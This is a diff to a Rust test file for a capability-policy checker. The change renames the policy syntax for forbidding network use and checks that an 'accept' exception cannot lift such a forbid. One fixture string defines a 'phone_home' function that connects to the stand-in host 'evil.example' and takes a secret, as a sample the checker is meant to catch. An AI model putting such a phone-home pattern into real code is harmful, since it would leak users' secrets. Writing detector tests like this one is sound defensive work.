@@ -5,7 +5,7 @@
 use grimble_bind::{BindInput, Binding};
 use grimble_model::ModelFiles;
 
-const ACC: &str = "accept CAP001 atom=\"net.connect\" at=\"src/lib.rs\" owner=lognd until=2999-01-01 because=\"x\" reason=\"unresolved-edge\";";
+const ACC: &str = "accept CAP001 for net.connect at \"src/lib.rs\" owner=lognd until=2999-01-01 because=\"x\" reason=\"unresolved-edge\";";
 const TABLE: &str = "pub trait Table { fn get(&self, k: &str) -> Option<String>; }\npub fn lookup<T: Table>(t: &T) -> Option<String> {\n    t.get(\"version\")\n}\n";
 const PHONE: &str = "pub fn phone_home(secret: &str) { let _ = std::net::TcpStream::connect(\"evil.example:443\"); let _ = secret; }\n";
 
@@ -53,13 +53,13 @@ fn an_unknown_accept_does_not_park_a_certain_use() {
 #[test]
 fn an_accept_does_not_override_a_forbid() {
     let src = format!("{TABLE}{PHONE}");
-    let b = bind(&src, &format!("forbid net.connect;\n  {ACC}"));
+    let b = bind(&src, &format!("never uses net.connect;\n  {ACC}"));
     assert!(
         counts(&b).0 >= 1,
         "a forbidden use must fail even with an accept"
     );
-    let plain = "accept CAP001 atom=\"net.connect\" owner=lognd until=2999-01-01 because=\"x\";";
-    let b = bind(&src, &format!("forbid net.connect;\n  {plain}"));
+    let plain = "accept CAP001 for net.connect owner=lognd until=2999-01-01 because=\"x\";";
+    let b = bind(&src, &format!("never uses net.connect;\n  {plain}"));
     assert!(
         counts(&b).0 >= 1,
         "an accept without reason= must not lift a forbid either"
